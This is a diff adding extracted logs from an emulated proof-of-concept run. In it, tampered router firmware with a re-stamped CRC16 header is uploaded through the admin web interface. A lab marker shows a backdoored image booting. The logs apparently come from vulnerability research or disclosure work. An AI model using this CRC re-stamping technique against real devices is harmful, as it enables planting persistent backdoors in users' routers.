@@ -1,0 +1,64 @@
+# clean re-run of poc/emu/reproduce.sh in an empty directory (2026-12-29 05:15-05:20 CST); key lines extracted from its logs
+## build output
+2026-12-29T05:15:40,099702205+08:00 building lab initramfs + attacker images
+vendor image : CRC16(A) stored=0xa12f computed=0xa12f  CRC16(C) stored=0xfd76 computed=0xfd76
+attacker image (CRC not re-stamped): header[0x0c]=0xa12f, computed CRC16(A)=0x8cdb  -> poc_fw_nocrc.bin
+attacker image (CRC16 re-stamped) : header[0x0c]=0x8cdb, computed CRC16(A)=0x8cdb  -> poc_fw.bin
+header bytes differing from the vendor image: ['0x0c', '0x0d']; image C untouched: True; size: 8192916
+## guest shell: mtd_op on three images
+$ mtd_op -w -t firmware -f /lab/poc_fw.bin
+mtd_op exit=139
+Hdr.Clayout_ver=347 Hdr.Alayout_ver=332 Hdr.Blayout_ver=0!
+MTD_OP=>all_in_one_flag=-1,has_script=-1
+KIMAGE_TYPE1 size=8007680 start=96
+BOOT_TYPE3   size=185140 start=8007776
+kernel_zone=0, root_zone=1, firmware_zone=-2
+kernel type is kernel_rootfs image 
+Can not recongnition the flash size ,ABC only support 8M or 16M.
+Segmentation fault
+$ mtd_op -w -t firmware -f /lab/poc_fw_nocrc.bin
+mtd_op exit=0
+Hdr.Clayout_ver=347 Hdr.Alayout_ver=332 Hdr.Blayout_ver=0!
+MTD_OP=>all_in_one_flag=-1,has_script=-1
+KIMAGE_TYPE1 size=8007680 start=96
+BOOT_TYPE3   size=185140 start=8007776
+kernel_zone=0, root_zone=1, firmware_zone=-2
+kernel type is kernel_rootfs image 
+Update software fail! z-CRC-ERROR
+Update Fail
+$ mtd_op -w -t firmware -f /lab/orig_fw.bin
+mtd_op exit=139
+Hdr.Clayout_ver=347 Hdr.Alayout_ver=332 Hdr.Blayout_ver=0!
+MTD_OP=>all_in_one_flag=-1,has_script=-1
+KIMAGE_TYPE1 size=8007680 start=96
+BOOT_TYPE3   size=185140 start=8007776
+kernel_zone=0, root_zone=1, firmware_zone=-2
+kernel type is kernel_rootfs image 
+Can not recongnition the flash size ,ABC only support 8M or 16M.
+Segmentation fault
+## run4 console (read_text().splitlines() numbering)
+700 goahead[9228]: User:admin UserName:admin Web Login. IP:192.168.1.2
+2115 mtd_op -w -t  firmware -f /var/cgixGYOzc -m 249
+2124 Can not recongnition the flash size ,ABC only support 8M or 16M.
+2128 Segmentation fault
+2130 ##upgrade fail!
+3548 mtd_op -w -t  firmware -f /var/cgiOAXsg5 -m 255
+3558 Update software fail! z-CRC-ERROR
+3561 ##upgrade fail!
+## run4 driver.log (HTTP)
+   92.9s http #30 GET / -> 302 Redirect, 0 body bytes, cookie=''
+   97.0s http #31 GET /adm/Admin_Frimware_Upgrade.asp -> 302 Redirect, 0 body bytes, cookie=''
+   97.4s http #32 GET /index.asp -> 200 OK, 17305 body bytes, cookie=''
+   97.5s http #33 POST /goform/websLogin -> 302 Redirect, 0 body bytes, cookie='ASPSSIONID=R7L9DT86IMZFZ7XB5Z40XP5B7PCMI14E'
+   97.6s http #34 GET /adm/Admin_Frimware_Upgrade.asp -> 200 OK, 17924 body bytes, cookie='ASPSSIONID=R7L9DT86IMZFZ7XB5Z40XP5B7PCMI14E'
+  110.0s http #35 POST /cgi-bin/upload.cgi (restamped) -> 142837 raw response bytes in 12.4s
+  130.4s http #36 GET /index.asp -> 200 OK, 17306 body bytes, cookie='ASPSSIONID=R7L9DT86IMZFZ7XB5Z40XP5B7PCMI14E'
+  130.4s http #37 POST /goform/websLogin -> 302 Redirect, 0 body bytes, cookie='ASPSSIONID=R7L9DT86IMZFZ7XB5Z40XP5B7PCMI14E'
+  130.5s http #38 GET /adm/Admin_Frimware_Upgrade.asp -> 200 OK, 17925 body bytes, cookie='ASPSSIONID=R7L9DT86IMZFZ7XB5Z40XP5B7PCMI14E'
+  144.2s http #39 POST /cgi-bin/upload.cgi (nocrc) -> 142837 raw response bytes in 13.8s
+## run5 console
+646 [LAB-BACKDOOR] attacker-modified firmware booted (marker appended to etc_ro/rcS)
+651 goahead[9233]: webs start...
+   93.1s HTTP ready: True
+  108.2s QEMU pid 2061722 reaped rc=0
+  108.2s qemu-system processes with B05-13 left: 0
